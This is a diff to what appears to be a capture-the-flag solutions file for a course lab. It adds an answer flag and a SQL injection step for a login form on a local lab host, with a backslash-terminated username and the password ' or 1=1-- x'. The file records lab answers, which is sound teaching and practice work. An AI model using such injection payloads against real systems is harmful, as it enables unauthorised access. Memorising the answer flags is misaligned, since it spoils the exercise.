@@ -40,3 +40,16 @@
 ```
 
 > **Answer:** `PJATK{Everythingmustmatch_198b90b}`
+
+## h 10.5
+```bash
+#Open http://192.168.100.110/sql5/
+#Enter the following values and submit:
+#Username:
+# xxxxxxxxxxxxxx\
+#Password:
+# or 1=1-- x
+#Submit the returned flag on the platform
+```
+
+> **Answer:** `PJATK{SoOrderWrongIs_f67231c}`
